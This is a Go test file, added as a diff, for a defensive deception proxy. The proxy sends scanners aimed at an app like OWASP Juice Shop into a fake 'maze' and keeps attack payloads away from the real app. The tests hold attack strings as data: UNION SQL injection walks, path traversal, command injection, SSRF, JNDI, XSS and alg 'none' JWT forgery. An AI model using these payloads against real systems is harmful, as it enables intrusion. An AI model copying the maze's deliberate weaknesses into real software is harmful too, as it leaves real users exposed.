@@ -1,0 +1,532 @@
+package main
+
+import (
+	"bytes"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"net/url"
+	"strings"
+	"sync"
+	"sync/atomic"
+	"testing"
+	"time"
+)
+
+// spa is a stand-in for an app like OWASP Juice Shop: unknown paths get the
+// index page with 200, unknown API paths get a 500 that names the path.
+type spa struct {
+	mu   sync.Mutex
+	seen []string
+}
+
+func (a *spa) ServeHTTP(w http.ResponseWriter, r *http.Request) {
+	w.Header().Set("X-Powered-By", "Express")
+	w.Header().Set("X-Recruiting", "/#/jobs")
+	a.mu.Lock()
+	a.seen = append(a.seen, r.URL.RequestURI())
+	a.mu.Unlock()
+	switch {
+	case r.URL.Path == "/robots.txt":
+		io.WriteString(w, "User-agent: *\nDisallow: /ftp\n")
+	case r.URL.Path == "/rest/products/search":
+		w.Header().Set("Content-Type", "application/json")
+		io.WriteString(w, `{"status":"success","data":[{"id":1,"name":"Apple Juice"}]}`)
+	case strings.HasPrefix(r.URL.Path, "/api/"):
+		w.Header().Set("Content-Type", "text/html")
+		w.WriteHeader(500)
+		io.WriteString(w, "<h1>Error: Unexpected path: "+r.URL.Path+"</h1>")
+	default:
+		w.Header().Set("Content-Type", "text/html; charset=UTF-8")
+		io.WriteString(w, "<html><head><title>OWASP Juice Shop</title></head><body><app-root></app-root></body></html>")
+	}
+}
+
+func (a *spa) saw(sub string) bool {
+	a.mu.Lock()
+	defer a.mu.Unlock()
+	for _, s := range a.seen {
+		if strings.Contains(s, sub) {
+			return true
+		}
+	}
+	return false
+}
+
+func setup(t *testing.T) (*server, *spa, *httptest.Server) {
+	return setupWith(t, nil)
+}
+
+func setupWith(t *testing.T, change func(*config)) (*server, *spa, *httptest.Server) {
+	t.Helper()
+	app := &spa{}
+	upstream := httptest.NewServer(app)
+	t.Cleanup(upstream.Close)
+	up, _ := url.Parse(upstream.URL)
+	cfg := config{threshold: 6, shield: true, bait: true, honey: []string{"/internal/", "/backup/"}}
+	if change != nil {
+		change(&cfg)
+	}
+	s := newServer(cfg, up, []byte("test-seed"), io.Discard)
+	s.maze.sleep = func(time.Duration) {}
+	front := httptest.NewServer(s)
+	t.Cleanup(front.Close)
+	return s, app, front
+}
+
+func get(t *testing.T, base, p, ua string) (int, string) {
+	t.Helper()
+	req, _ := http.NewRequest("GET", base+p, nil)
+	req.Header.Set("User-Agent", ua)
+	resp, err := http.DefaultClient.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer resp.Body.Close()
+	b, _ := io.ReadAll(resp.Body)
+	return resp.StatusCode, string(b)
+}
+
+const browser = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36"
+
+func TestPeopleGetTheRealAppWithBait(t *testing.T) {
+	_, _, front := setup(t)
+	code, body := get(t, front.URL, "/", browser)
+	if code != 200 || !strings.Contains(body, "<app-root>") || !strings.Contains(body, "/internal/portal/") {
+		t.Fatalf("index: %d %q", code, body)
+	}
+	_, robots := get(t, front.URL, "/robots.txt", browser)
+	if !strings.Contains(robots, "Disallow: /ftp") || !strings.Contains(robots, "Disallow: /internal/") {
+		t.Fatalf("robots: %q", robots)
+	}
+	// A person who mistypes a URL still gets the app's own answer.
+	_, body = get(t, front.URL, "/.env", browser)
+	if !strings.Contains(body, "<app-root>") {
+		t.Fatalf("unflagged /.env should pass through, got %q", body)
+	}
+}
+
+func TestToolsAreSentIntoTheMaze(t *testing.T) {
+	_, _, front := setup(t)
+	_, body := get(t, front.URL, "/.env", "sqlmap/1.8")
+	if !strings.Contains(body, "DB_PASSWORD=") {
+		t.Fatalf("flagged /.env should be the maze's, got %q", body)
+	}
+	// Unknown API paths answer 500 upstream; the fingerprint still catches them.
+	code, body := get(t, front.URL, "/api/v2/users", "sqlmap/1.8")
+	if code != 200 || !strings.Contains(body, `"data"`) {
+		t.Fatalf("flagged unknown API path: %d %q", code, body)
+	}
+	// Real paths stay real.
+	_, body = get(t, front.URL, "/rest/products/search?q=apple", "sqlmap/1.8")
+	if !strings.Contains(body, "Apple Juice") {
+		t.Fatalf("real endpoint changed: %q", body)
+	}
+}
+
+// Maze answers wear the real app's headers, not a made-up nginx/PHP.
+func TestMazeWearsTheAppsHeaders(t *testing.T) {
+	_, _, front := setup(t)
+	get(t, front.URL, "/", browser)
+	req, _ := http.NewRequest("GET", front.URL+"/.env", nil)
+	req.Header.Set("User-Agent", "sqlmap/1.8")
+	resp, err := http.DefaultClient.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	h := resp.Header
+	if h.Get("X-Powered-By") != "Express" || h.Get("X-Recruiting") != "/#/jobs" || h.Get("Server") != "" {
+		t.Fatalf("maze headers: %v", h)
+	}
+}
+
+func TestHoneyPathFlagsAnyone(t *testing.T) {
+	s, _, front := setup(t)
+	get(t, front.URL, "/internal/portal/", browser)
+	for _, c := range s.det.snapshot() {
+		if !c.Flagged {
+			t.Fatal("honey path should flag the client")
+		}
+	}
+}
+
+func TestShieldKeepsPayloadsFromTheRealApp(t *testing.T) {
+	_, app, front := setup(t)
+	get(t, front.URL, "/rest/products/search?q=apple", "curl/8.5.0")
+	_, body := get(t, front.URL, "/rest/products/search?q="+url.QueryEscape("')) UNION SELECT id,email,password FROM Users--"), "curl/8.5.0")
+	if app.saw("UNION") {
+		t.Fatal("payload reached the real app")
+	}
+	if !strings.Contains(body, "Apple Juice") {
+		t.Fatalf("shield should replay the ordinary answer, got %q", body)
+	}
+}
+
+func TestSameURLSameContent(t *testing.T) {
+	a := newMaze([]byte("k"), nil)
+	b := newMaze([]byte("k"), nil)
+	for _, p := range []string{"/backup/", "/backup/db/users_2026-03-01.sql", "/api/v2/internal/users?page=2", "/internal/portal/reports/"} {
+		ra, rb := httptest.NewRecorder(), httptest.NewRecorder()
+		a.serve(ra, httptest.NewRequest("GET", p, nil), nil, kindNone)
+		b.serve(rb, httptest.NewRequest("GET", p, nil), nil, kindNone)
+		if ra.Body.String() != rb.Body.String() {
+			t.Fatalf("%s differs between runs", p)
+		}
+	}
+	c := newMaze([]byte("other"), nil)
+	rc := httptest.NewRecorder()
+	c.serve(rc, httptest.NewRequest("GET", "/backup/", nil), nil, kindNone)
+	ra := httptest.NewRecorder()
+	a.serve(ra, httptest.NewRequest("GET", "/backup/", nil), nil, kindNone)
+	if rc.Body.String() == ra.Body.String() {
+		t.Fatal("a different seed should give a different maze")
+	}
+}
+
+func TestFakeSQLInjectionWalksLikeTheRealThing(t *testing.T) {
+	m := newMaze([]byte("k"), nil)
+	slept := time.Duration(0)
+	m.sleep = func(d time.Duration) { slept += d }
+	param := ""
+	call := func(q string) (int, string) {
+		rec := httptest.NewRecorder()
+		r := httptest.NewRequest("GET", "/api/v2/internal/orders?"+param+"="+url.QueryEscape(q), nil)
+		kind := payloadKind(r.URL.Path, r.URL.RawQuery, nil)
+		m.serve(rec, r, nil, kind)
+		return rec.Code, rec.Body.String()
+	}
+	// A third of parameters are drawn "safe"; use the first injectable one.
+	for _, p := range []string{"sort", "q", "filter", "id", "status"} {
+		param = p
+		if code, _ := call("updated_at'"); code == 500 {
+			break
+		}
+		param = ""
+	}
+	if param == "" {
+		t.Fatal("no injectable parameter among five")
+	}
+	if _, b := call("updated_at'"); !strings.Contains(b, "SQL syntax") {
+		t.Fatalf("quote should give a syntax error: %q", b)
+	}
+	call("x' AND SLEEP(5)-- -")
+	if slept != 5*time.Second {
+		t.Fatalf("SLEEP(5) slept %v", slept)
+	}
+	width := 0
+	for n := 1; n <= 10; n++ {
+		cols := strings.TrimSuffix(strings.Repeat("NULL,", n), ",")
+		if code, _ := call("x' UNION SELECT " + cols + "-- -"); code == 200 {
+			width = n
+			break
+		}
+	}
+	if width == 0 {
+		t.Fatal("no UNION width worked")
+	}
+	exprs := []string{"database()"}
+	for len(exprs) < width {
+		exprs = append(exprs, "NULL")
+	}
+	_, b := call("x' UNION SELECT " + strings.Join(exprs, ",") + "-- -")
+	if !strings.Contains(b, m.t().DB) {
+		t.Fatalf("database() not reflected: %q", b)
+	}
+	exprs[0] = "group_concat(table_name)"
+	_, b = call("x' UNION SELECT " + strings.Join(exprs, ",") + " FROM information_schema.tables WHERE table_schema=database()-- -")
+	if !strings.Contains(b, "users") && !strings.Contains(b, "sessions") && !strings.Contains(b, "settings") {
+		t.Fatalf("no tables listed: %q", b)
+	}
+}
+
+// An agent that injects into the record id of a REST path must see one
+// consistent database, however it spells its spaces.
+func TestPathInjectionWalksLikeTheRealThing(t *testing.T) {
+	m := newMaze([]byte("k"), nil)
+	res := ""
+	call := func(payload string) (int, string) {
+		u := &url.URL{Path: "/api/" + res + "/" + payload}
+		r := httptest.NewRequest("GET", u.EscapedPath(), nil)
+		rec := httptest.NewRecorder()
+		m.serve(rec, r, nil, payloadKind(r.URL.Path, r.URL.RawQuery, nil))
+		return rec.Code, rec.Body.String()
+	}
+	for _, x := range []string{"products", "orders", "users", "invoices", "tickets"} {
+		res = x
+		if code, _ := call("7'"); code == 500 {
+			break
+		}
+		res = ""
+	}
+	if res == "" {
+		t.Fatal("no injectable resource among five")
+	}
+	if _, b := call("7'"); !strings.Contains(b, "SQL syntax") {
+		t.Fatalf("quote should give a syntax error: %q", b)
+	}
+	if _, b := call("7 AND 1=1--"); !strings.Contains(b, `"id": 7`) {
+		t.Fatalf("a true condition should show record 7: %q", b)
+	}
+	if _, b := call("7 AND 1=2--"); !strings.Contains(b, `"total": 0`) {
+		t.Fatalf("a false condition should show nothing: %q", b)
+	}
+	width := 0
+	for n := 1; n <= 10; n++ {
+		cols := strings.TrimSuffix(strings.Repeat("NULL,", n), ",")
+		if code, _ := call("7 UNION SELECT " + cols + "--"); code == 200 {
+			width = n
+			break
+		}
+	}
+	if width == 0 {
+		t.Fatal("no UNION width worked")
+	}
+	exprs := []string{"database()"}
+	for len(exprs) < width {
+		exprs = append(exprs, "NULL")
+	}
+	_, spaced := call("7 UNION SELECT " + strings.Join(exprs, ",") + "--")
+	_, commented := call("7/**/UNION/**/SELECT/**/" + strings.Join(exprs, ",") + "--")
+	if !strings.Contains(spaced, m.t().DB) || spaced != commented {
+		t.Fatalf("database() should be reflected the same either way:\n%s\n%s", spaced, commented)
+	}
+}
+
+func TestPathInjection(t *testing.T) {
+	for _, c := range []struct{ in, at, val string }{
+		{"/api/orders/7' OR 1=1--", "/api/orders/7", "7' OR 1=1--"},
+		{"/api/orders/7/**/UNION/**/SELECT/**/1--", "/api/orders/7", "7/**/UNION/**/SELECT/**/1--"},
+		{"/api/orders/**/UNION/**/SELECT/**/1--", "/api/orders", "**/UNION/**/SELECT/**/1--"},
+		{"/api/orders/7", "", ""},
+		{"/static/main.css", "", ""},
+	} {
+		if at, val := pathInjection(c.in); at != c.at || val != c.val {
+			t.Errorf("pathInjection(%q) = %q, %q; want %q, %q", c.in, at, val, c.at, c.val)
+		}
+	}
+}
+
+func TestLeakedCredentialsOpenTheFakeAdmin(t *testing.T) {
+	m := newMaze([]byte("k"), nil)
+	rec := httptest.NewRecorder()
+	m.serve(rec, httptest.NewRequest("GET", "/internal/portal/admin/", nil), nil, kindNone)
+	if rec.Code != http.StatusFound {
+		t.Fatalf("admin without a session: %d", rec.Code)
+	}
+	user := m.user(0)
+	form := url.Values{"username": {user}, "password": {m.password(user)}}
+	req := httptest.NewRequest("POST", "/internal/portal/login", strings.NewReader(form.Encode()))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	rec = httptest.NewRecorder()
+	m.serve(rec, req, []byte(form.Encode()), kindNone)
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), `"token"`) {
+		t.Fatalf("login with leaked creds: %d %s", rec.Code, rec.Body.String())
+	}
+	cookie := rec.Result().Cookies()[0]
+	req = httptest.NewRequest("GET", "/internal/portal/admin/", nil)
+	req.AddCookie(cookie)
+	rec = httptest.NewRecorder()
+	m.serve(rec, req, nil, kindNone)
+	if rec.Code != 200 {
+		t.Fatalf("admin with session: %d", rec.Code)
+	}
+	// alg "none" is accepted too.
+	none := b64url(`{"alg":"none","typ":"JWT"}`) + "." + b64url(`{"sub":"x","role":"admin"}`) + "."
+	req = httptest.NewRequest("GET", "/api/v2/internal/admin/keys", nil)
+	req.Header.Set("Authorization", "Bearer "+none)
+	rec = httptest.NewRecorder()
+	m.serve(rec, req, nil, kindNone)
+	if rec.Code != 200 {
+		t.Fatalf("alg none: %d", rec.Code)
+	}
+}
+
+func TestEnvFileLeaksWorkingCredentials(t *testing.T) {
+	m := newMaze([]byte("k"), nil)
+	rec := httptest.NewRecorder()
+	m.serve(rec, httptest.NewRequest("GET", "/backup/.env", nil), nil, kindNone)
+	if !strings.Contains(rec.Body.String(), "ADMIN_DEFAULT_PASSWORD="+m.password(m.user(0))) {
+		t.Fatalf(".env should leak the admin password that the login accepts")
+	}
+}
+
+func TestPeopleAreNotFlagged(t *testing.T) {
+	d := newDetector(6)
+	for _, p := range []string{"/", "/products", "/search", "/about", "/cart", "/login", "/favicon.ico", "/missing-page"} {
+		d.observe("1.2.3.4", "GET", p, "q=O'Brien", browser, nil)
+	}
+	if d.isFlagged("1.2.3.4") {
+		t.Fatalf("browser flagged: %+v", d.snapshot()["1.2.3.4"])
+	}
+}
+
+func TestPayloadKinds(t *testing.T) {
+	cases := map[string]string{
+		"id=1 UNION SELECT 1,2,3":         kindSQLi,
+		"file=../../../../etc/passwd":     kindTraversal,
+		"host=127.0.0.1;id":               kindCmd,
+		"name={{7*7}}":                    kindSSTI,
+		"url=http://169.254.169.254/":     kindSSRF,
+		"q=<script>alert(1)</script>":     kindXSS,
+		"q=shoes":                         kindNone,
+		"x=${jndi:ldap://a/b}":            kindJNDI,
+		"sort=updated_at' AND SLEEP(5)--": kindSQLi,
+	}
+	for q, want := range cases {
+		if got := payloadKind("/x", url.QueryEscape(q), nil); got != want {
+			// the detector also sees the raw query
+			if got2 := payloadKind("/x", q, nil); got2 != want {
+				t.Errorf("%q: got %q/%q want %q", q, got, got2, want)
+			}
+		}
+	}
+}
+
+func TestInjectComment(t *testing.T) {
+	out := injectComment([]byte("<html><body>x</BODY></html>"), "<!-- c -->")
+	if !bytes.Contains(out, []byte("x<!-- c -->\n</BODY>")) {
+		t.Fatalf("%s", out)
+	}
+}
+
+func TestBoundedMapStopsGrowing(t *testing.T) {
+	b := boundedMap{limit: 3}
+	for i := 0; i < 10; i++ {
+		b.Store(strings.Repeat("k", i+1), i)
+	}
+	n := 0
+	b.m.Range(func(any, any) bool { n++; return true })
+	if n != 3 || !b.Full() {
+		t.Fatalf("stored %d keys, want 3", n)
+	}
+	b.Store("k", 99) // updating an existing key still works
+	if v, _ := b.Load("k"); v != 99 {
+		t.Fatalf("update lost: %v", v)
+	}
+}
+
+func TestToolUserAgentCaughtAfterCurl(t *testing.T) {
+	d := newDetector(6)
+	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil)
+	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil)
+	if d.isFlagged("9.9.9.9") {
+		t.Fatal("curl alone should not flag")
+	}
+	d.observe("9.9.9.9", "GET", "/", "", "sqlmap/1.8#stable", nil)
+	if !d.isFlagged("9.9.9.9") {
+		t.Fatal("sqlmap after curl should flag")
+	}
+}
+
+func counted(s *server, d string) int64 {
+	if v, ok := s.counters.Load(d); ok {
+		return v.(*atomic.Int64).Load()
+	}
+	return 0
+}
+
+// Observe mode decides as usual, logs it, and changes nothing.
+func TestObserveChangesNothing(t *testing.T) {
+	s, app, front := setupWith(t, func(c *config) { c.observe = true })
+	_, body := get(t, front.URL, "/", browser)
+	if strings.Contains(body, "/internal/portal/") {
+		t.Fatal("observe mode should add no bait")
+	}
+	_, body = get(t, front.URL, "/.env", "sqlmap/1.8")
+	if !strings.Contains(body, "<app-root>") {
+		t.Fatalf("observe mode should pass /.env through, got %q", body)
+	}
+	get(t, front.URL, "/rest/products/search?q=apple", "sqlmap/1.8")
+	get(t, front.URL, "/rest/products/search?q="+url.QueryEscape("' UNION SELECT 1--"), "sqlmap/1.8")
+	if !app.saw("UNION") {
+		t.Fatal("observe mode should let the payload through")
+	}
+	if counted(s, "observe:maze:missing") != 1 || counted(s, "observe:shield") != 1 {
+		t.Fatalf("observed decisions not logged: missing=%d shield=%d", counted(s, "observe:maze:missing"), counted(s, "observe:shield"))
+	}
+}
+
+func TestAllowedClientsAreNeverFlagged(t *testing.T) {
+	s, _, front := setupWith(t, func(c *config) {
+		c.allow, _ = parseAllow("127.0.0.0/8")
+	})
+	_, body := get(t, front.URL, "/.env", "sqlmap/1.8")
+	if !strings.Contains(body, "<app-root>") {
+		t.Fatalf("allowed client got the maze: %q", body)
+	}
+	get(t, front.URL, "/internal/portal/", "sqlmap/1.8")
+	for _, c := range s.det.snapshot() {
+		if c.Flagged {
+			t.Fatal("allowed client was flagged")
+		}
+	}
+	if counted(s, "pass:allow") != 2 {
+		t.Fatalf("pass:allow = %d", counted(s, "pass:allow"))
+	}
+}
+
+// Behind a proxy, only the address the proxy appended can be trusted.
+func TestForwardedForUsesTheProxysEntry(t *testing.T) {
+	s := &server{cfg: config{trustXFF: true}}
+	r := httptest.NewRequest("GET", "/", nil)
+	r.Header.Add("X-Forwarded-For", "6.6.6.6, 1.2.3.4")
+	r.Header.Add("X-Forwarded-For", "203.0.113.9")
+	if got := s.clientKey(r); got != "203.0.113.9" {
+		t.Fatalf("clientKey = %q", got)
+	}
+}
+
+func TestParseAllow(t *testing.T) {
+	nets, err := parseAllow(" 10.0.0.0/8, 203.0.113.7 ,2001:db8::1")
+	if err != nil || len(nets) != 3 || nets[1].String() != "203.0.113.7/32" || nets[2].String() != "2001:db8::1/128" {
+		t.Fatalf("parseAllow: %v %v", nets, err)
+	}
+	if _, err := parseAllow("not-an-ip"); err == nil {
+		t.Fatal("bad entry accepted")
+	}
+}
+
+// The maze takes the app's name from its home page, before anyone arrives.
+func TestMazeWearsTheAppsName(t *testing.T) {
+	s, _, front := setup(t)
+	s.warmUp(1)
+	if s.maze.t().Org != "OWASP Juice Shop" || s.maze.t().Domain != "juice-shop.internal" {
+		t.Fatalf("theme: %+v", *s.maze.t())
+	}
+	_, body := get(t, front.URL, "/internal/portal/login", "sqlmap/1.8")
+	if !strings.Contains(body, "OWASP Juice Shop") {
+		t.Fatalf("maze page should carry the app's name: %q", body)
+	}
+	// Once the maze has spoken, its name stays.
+	if s.maze.adopt("Other Corp") {
+		t.Fatal("name changed after the maze answered")
+	}
+}
+
+func TestThemeFor(t *testing.T) {
+	for in, want := range map[string]string{
+		"OWASP Juice Shop":      "OWASP Juice Shop",
+		"Home | Acme Corp":      "Acme Corp",
+		"Acme Corp - Dashboard": "Acme Corp",
+		"Welcome &amp; Acme":    "Welcome & Acme",
+		"":                      "",
+		strings.Repeat("x", 80): "",
+	} {
+		th, ok := themeFor(in)
+		if got := th.Org; got != want || ok != (want != "") {
+			t.Errorf("themeFor(%q) = %q, %v", in, got, ok)
+		}
+	}
+}
+
+// XSS sent to an API gets JSON back, as an API would answer.
+func TestAPIAnswersXSSInJSON(t *testing.T) {
+	m := newMaze([]byte("k"), nil)
+	rec := httptest.NewRecorder()
+	r := httptest.NewRequest("GET", "/api/products/search?q="+url.QueryEscape("<script>alert(1)</script>"), nil)
+	m.serve(rec, r, nil, kindXSS)
+	if !strings.HasPrefix(rec.Header().Get("Content-Type"), "application/json") || !strings.Contains(rec.Body.String(), `"query"`) {
+		t.Fatalf("API XSS answer: %s %q", rec.Header().Get("Content-Type"), rec.Body.String())
+	}
+}
